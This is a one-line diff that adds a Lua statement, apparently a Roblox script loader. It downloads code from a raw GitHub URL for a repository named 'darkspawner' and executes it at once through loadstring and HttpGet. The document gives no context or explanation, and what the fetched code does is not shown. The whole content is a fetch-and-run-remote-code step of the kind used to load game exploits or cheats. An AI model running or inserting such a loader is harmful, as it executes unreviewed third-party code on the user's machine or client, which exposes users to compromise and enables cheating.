@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/xscriptdark/darkspawner/refs/heads/main/lua"))()
